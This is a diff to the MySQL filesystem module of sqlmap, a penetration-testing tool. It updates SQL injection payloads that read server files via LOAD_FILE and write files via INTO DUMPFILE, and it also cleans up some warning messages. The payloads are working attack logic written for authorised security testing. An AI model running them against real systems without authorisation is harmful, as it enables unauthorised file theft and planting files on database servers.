@@ -1,9 +1,11 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
+
+import os
 
 from lib.core.agent import agent
 from lib.core.common import getSQLSnippet
@@ -12,6 +14,7 @@ from lib.core.common import isTechniqueAvailable
 from lib.core.common import popValue
 from lib.core.common import pushValue
 from lib.core.common import randomStr
+from lib.core.common import setTechnique
 from lib.core.common import singleTimeWarnMessage
 from lib.core.compat import xrange
 from lib.core.data import conf
@@ -52,7 +55,7 @@ class Filesystem(GenericFilesystem):
         debugMsg = "saving hexadecimal encoded content of file '%s' " % remoteFile
         debugMsg += "into temporary file '%s'" % tmpFile
         logger.debug(debugMsg)
-        inject.goStacked("SELECT HEX(LOAD_FILE('%s')) INTO DUMPFILE '%s'" % (remoteFile, tmpFile))
+        inject.goStacked("SELECT IFNULL(HEX(LOAD_FILE('%s')),'') INTO DUMPFILE '%s'" % (remoteFile, tmpFile))  # Note: NULL (e.g. missing file) is being written as a NUL character
 
         debugMsg = "loading the content of hexadecimal encoded file "
         debugMsg += "'%s' into support table" % remoteFile
@@ -67,7 +70,7 @@ class Filesystem(GenericFilesystem):
 
             if conf.direct or isTechniqueAvailable(PAYLOAD.TECHNIQUE.UNION):
                 if not kb.bruteMode:
-                    warnMsg += ", going to fall-back to simpler UNION technique"
+                    warnMsg += ", going to fall back to simpler UNION technique"
                     logger.warning(warnMsg)
                 result = self.nonStackedReadFile(remoteFile)
             else:
@@ -97,8 +100,8 @@ class Filesystem(GenericFilesystem):
 
         if kb.injection.place == PLACE.GET and fcEncodedStrLen > 8000:
             warnMsg = "as the injection is on a GET parameter and the file "
-            warnMsg += "to be written hexadecimal value is %d " % fcEncodedStrLen
-            warnMsg += "bytes, this might cause errors in the file "
+            warnMsg += "to be written is %d bytes long (hex-encoded), " % fcEncodedStrLen
+            warnMsg += "this might cause errors in the file "
             warnMsg += "writing process"
             logger.warning(warnMsg)
 
@@ -107,7 +110,8 @@ class Filesystem(GenericFilesystem):
 
         pushValue(kb.forceWhere)
         kb.forceWhere = PAYLOAD.WHERE.NEGATIVE
-        sqlQuery = "%s INTO DUMPFILE '%s'" % (fcEncodedStr, remoteFile)
+        sqlQuery = "CAST(%s AS BINARY) INTO DUMPFILE '%s'" % (fcEncodedStr, remoteFile)  # Note: prevents conversion to (character) type of the UNION column and truncation of larger (>64KB) files on MariaDB
+        setTechnique(PAYLOAD.TECHNIQUE.UNION)     # Note: otherwise, the one used by the last query (e.g. boolean-based blind)
         unionUse(sqlQuery, unpack=False)
         kb.forceWhere = popValue()
 
@@ -125,9 +129,9 @@ class Filesystem(GenericFilesystem):
         fcEncodedStrLen = len(fcEncodedStr)
 
         if kb.injection.place == PLACE.GET and fcEncodedStrLen > 8000:
-            warnMsg = "the injection is on a GET parameter and the file "
-            warnMsg += "to be written hexadecimal value is %d " % fcEncodedStrLen
-            warnMsg += "bytes, this might cause errors in the file "
+            warnMsg = "as the injection is on a GET parameter and the file "
+            warnMsg += "to be written is %d bytes long (hex-encoded), " % fcEncodedStrLen
+            warnMsg += "this might cause errors in the file "
             warnMsg += "writing process"
             logger.warning(warnMsg)
 
@@ -163,7 +167,8 @@ class Filesystem(GenericFilesystem):
 
         logger.debug("inserting the hexadecimal encoded file to the support table")
 
-        inject.goStacked("SET GLOBAL max_allowed_packet = %d" % (1024 * 1024))  # 1MB (Note: https://github.com/sqlmapproject/sqlmap/issues/3230)
+        # at least 1MB, while never decreasing the current value (Note: https://github.com/sqlmapproject/sqlmap/issues/3230)
+        inject.goStacked("SET GLOBAL max_allowed_packet = CAST(GREATEST(@@global.max_allowed_packet,%d) AS UNSIGNED)" % max(1024 * 1024, os.path.getsize(localFile) + 2048))
 
         for sqlQuery in sqlQueries:
             inject.goStacked(sqlQuery)
@@ -171,7 +176,7 @@ class Filesystem(GenericFilesystem):
         debugMsg = "exporting the %s file content to file '%s'" % (fileType, remoteFile)
         logger.debug(debugMsg)
 
-        # Reference: http://dev.mysql.com/doc/refman/5.1/en/select.html
+        # Reference: https://dev.mysql.com/doc/refman/5.1/en/select.html
         inject.goStacked("SELECT %s FROM %s INTO DUMPFILE '%s'" % (self.tblField, self.fileTblName, remoteFile), silent=True)
 
         return self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
